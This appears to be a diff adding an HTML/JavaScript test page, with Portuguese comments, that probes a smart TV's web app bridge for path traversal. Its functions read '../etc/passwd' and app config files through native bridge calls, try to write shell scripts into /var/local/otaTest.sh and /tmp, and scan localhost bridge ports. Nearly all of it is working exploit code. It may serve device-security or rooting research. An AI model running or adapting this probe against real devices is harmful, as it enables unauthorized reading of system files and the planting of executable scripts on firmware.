@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Traversal Investigator - 55A60QUV</title>
+<style>
+  html, body { margin: 0; padding: 10px; background: #000; color: #ccc; font-family: monospace; }
+  #out { padding: 10px; white-space: pre-wrap; }
+  .ok { color: #8f8; } .err { color: #f88; } .warn { color: #fd6; } .hdr { color: #6cf; }
+  button { background: #222; color: #8f8; border: 2px solid #8f8; padding: 10px 20px; margin: 5px; font-size: 16px; cursor: pointer; }
+  button:hover { background: #333; }
+  .section { border: 1px solid #333; margin: 10px 0; padding: 10px; }
+</style>
+</head>
+<body>
+<h1>Traversal Investigator</h1>
+<div class="section">
+<button onclick="runAllTests()">RUN ALL TESTS</button>
+<button onclick="clearOutput()">CLEAR</button>
+</div>
+<div id="out">Clique para iniciar investigação...</div>
+
+<script>
+(function () {
+  var el = document.getElementById("out");
+
+  function line(t, c) {
+    var d = document.createElement("div");
+    d.textContent = t;
+    if (c) d.className = c;
+    el.appendChild(d);
+  }
+
+  function hiCall(action, params) {
+    try {
+      if (typeof HiUtils_createRequest === "function") {
+        var r = HiUtils_createRequest(action, params);
+        if (r && typeof r === "object") return { ret: r.ret, msg: String(r.msg || "") };
+        return { value: String(r) };
+      }
+      return { error: "no bridge - HiUtils_createRequest not available" };
+    } catch (e) { return { exception: String(e) }; }
+  }
+
+  function isOk(ret) {
+    if (ret === true) return true;
+    if (typeof ret === "number") return ret !== 0;
+    if (typeof ret === "string") return ret !== "" && ret !== "0";
+    return false;
+  }
+
+  // Test 1: Verificar diferentes caminhos de escrita
+  async function testWritePaths() {
+    line("\n=== TESTE 1: Diferentes caminhos de escrita ===", "hdr");
+
+    var testPaths = [
+      "../var/local/otaTest.sh",
+      "/var/local/otaTest.sh",
+      "./otaTest.sh",
+      "../tmp/otaTest.sh",
+      "/tmp/otaTest.sh"
+    ];
+
+    for (var path of testPaths) {
+      var r = hiCall("fileWrite", {
+        path: path,
+        mode: 6,
+        writedata: "#!/bin/sh\necho test"
+      });
+      var status = isOk(r.ret) ? "✓ OK" : "✗ FAIL";
+      line(status + " " + path + ": " + (r.msg || r.error || r.exception || "unknown"),
+           isOk(r.ret) ? "ok" : "err");
+    }
+  }
+
+  // Test 2: Confirmar traversal read
+  async function testTraversalRead() {
+    line("\n=== TESTE 2: Confirmação de traversal read ===", "hdr");
+
+    var r = hiCall("fileRead", { path: "../etc/passwd", mode: 6 });
+    if (isOk(r.ret) && r.msg && r.msg.indexOf("root:") === 0) {
+      line("✓ Traversal READ CONFIRMO - primeira linha: " + r.msg.split('\n')[0], "ok");
+    } else {
+      line("✗ Traversal read BLOQUEADO", "err");
+    }
+  }
+
+  // Test 3: Verificar arquivos sensíveis via read
+  async function testSensitiveFiles() {
+    line("\n=== TESTE 3: Arquivos sensíveis via read ===", "hdr");
+
+    var paths = [
+      "../etc/passwd",
+      "../var/local/otaTest.sh",
+      "../APPS/pkgs/appinfo.json",
+      "../config/directfbrc"
+    ];
+
+    paths.forEach(p => {
+      var r = hiCall("fileRead", { path: p, mode: 6 });
+      var status = isOk(r.ret) ? "READ OK" : "READ FAIL";
+      line(status + " " + p, isOk(r.ret) ? "ok" : "err");
+    });
+  }
+
+  // Test 4: Verificar variáveis de ambiente de runtime
+  async function testRuntimeEnv() {
+    line("\n=== TESTE 4: Variáveis de runtime ===", "hdr");
+
+    line("User Agent: " + navigator.userAgent, "warn");
+    line("Location: " + location.origin + location.pathname, "warn");
+
+    if (window.vowOS) {
+      line("vowOS DISPONÍVEL", "ok");
+      try {
+        var appInfo = window.vowOS?.app?.getAppId?.();
+        line("App ID: " + appInfo, "ok");
+      } catch(e) {}
+    } else {
+      line("vowOS NÃO disponível", "warn");
+    }
+  }
+
+  // Test 5: Verificar WebSDK
+  async function testWebSDK() {
+    line("\n=== TESTE 5: Verificar WebSDK_createFileRequest ===", "hdr");
+
+    if (typeof WebSDK_createFileRequest !== 'undefined') {
+      line("WebSDK_createFileRequest DISPONÍVEL", "ok");
+
+      // Tentar usa-lo
+      try {
+        var p = { path: "../tmp/test.txt", mode: 6, writedata: "test" };
+        var raw = WebSDK_createFileRequest("fileWrite", JSON.stringify(p));
+        line("WebSDK result: " + (raw?.ret || raw || "unknown"),
+             (raw && raw.ret) ? "ok" : "err");
+      } catch(e) {
+        line("WebSDK error: " + String(e), "err");
+      }
+    } else {
+      line("WebSDK_createFileRequest NÃO disponível", "warn");
+    }
+  }
+
+  // Test 6: Verificar bridge local
+  async function testLocalBridge() {
+    line("\n=== TESTE 6: Teste conexão bridge local ===", "hdr");
+
+    // Testar HTTP local
+    try {
+      var r = await fetch("http://localhost:9009/");
+      line("HTTP localhost:9009 - status: " + r.status, r.ok ? "ok" : "warn");
+    } catch(e) {
+      line("HTTP localhost:9009 - error: " + e.message, "err");
+    }
+
+    try {
+      var r = await fetch("https://localhost:9888/");
+      line("HTTPS localhost:9888 - status: " + r.status, r.ok ? "ok" : "warn");
+    } catch(e) {
+      line("HTTPS localhost:9888 - error: " + e.message, "err");
+    }
+  }
+
+  // Teste principal
+  window.runAllTests = async function() {
+    line("=== INVESTIGAÇÃO DE TRAVERSAL - 55A60QUV V0000.09.60L.Q0623 ===", "hdr");
+    line("Timestamp: " + new Date().toISOString(), "warn");
+
+    await testTraversalRead();
+    await testWritePaths();
+    await testSensitiveFiles();
+    await testRuntimeEnv();
+    await testWebSDK();
+    await testLocalBridge();
+
+    line("\n=== RESUMO ===", "hdr");
+    line("Se apenas READ funciona, o firmware bloqueia WRITE via app config.", "warn");
+    line("Verifique se há caminhos alternativos ou patches disponíveis.", "warn");
+  };
+
+  window.clearOutput = function() {
+    el.innerHTML = "";
+  };
+
+})();
+</script>
+</body>
+</html>
